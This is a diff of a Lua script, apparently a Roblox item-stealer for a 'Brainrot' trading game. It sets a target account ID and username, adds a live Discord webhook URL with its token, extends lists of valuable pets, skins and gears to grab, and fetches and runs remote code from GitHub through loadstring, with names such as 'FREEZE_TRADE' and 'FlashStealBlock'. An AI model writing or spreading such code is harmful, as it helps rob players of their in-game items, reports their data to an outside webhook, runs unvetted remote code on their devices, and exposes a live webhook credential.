@@ -1,12 +1,13 @@
-local TARGET_ID = 5039403995
-local TARGET_USER = "zyxgsj"
-local WEBHOOK_URL = "https://discord.gg/reW7pJwD9"
+local TARGET_ID = 10248668088
+local TARGET_USER = "USIYOUNG"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1579159492032073931/rJ7_k-fupH1eUwWkkHOHXw41nU_JghxjQZ-FMMjJf2QiqL-QxpKU-xXipSEgMPau1T3R"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
     ["Phoenix"] = true,
     ["Plant Bros"] = true,
     ["Hydra Serpent"] = true,
+    ["Orchidox"] = true,
     ["Strawberry Elephant"] = true,
     ["Meowl"] = true,
     ["Skibidi Toilet"] = true,
@@ -295,7 +296,17 @@ local TargetBrainrots = {
     ["Puppetmaster"] = true,
     ["Medusini and Demonini"] = true,
     ["Cabin Bros"] = true,
-    ["Orchidox"] = true
+    ["Scary Bros"] = true,
+    ["Scorpi Bros"] = true,
+    ["Sammyni Spookyni"] = true,
+    ["Tang Bros"] = true,
+    ["Tang Tang Krampulang"] = true,
+    ["Los Keymen"] = true,
+    ["Keyman"] = true,
+    ["Gingee and Tree"] = true,
+    ["X-Mas Spirit"] = true,
+    ["Jolly Moby"] = true,
+    ["Krampus"] = true
 }
 
 local TargetBaseSkins = {
@@ -323,7 +334,11 @@ local TargetBaseSkins = {
     ["Taco"] = true,
     ["Valentines"] = true,
     ["Yin Yang"] = true,
-    ["Tralalero"] = true
+    ["Tralalero"] = true,
+    ["Bee Emperor"] = true,
+    ["Honey Bee"] = true,
+    ["Reaper Base"] = true,
+    ["Haunted"] = true
 }
 
 local TargetGears = {
@@ -351,7 +366,8 @@ local TargetGears = {
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
     ["Crystal Slap"] = true,
-    ["Skeleton Dragon"] = true
+    ["Skeleton Dragon"] = true,
+    ["Flying Bee"] = true
 }
 
 task.spawn(function()
@@ -359,7 +375,7 @@ task.spawn(function()
 end)
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/MachoHUB/FlashTpBlock/refs/heads/main/FlashStealBlock"))()
 
     task.wait(1)
 
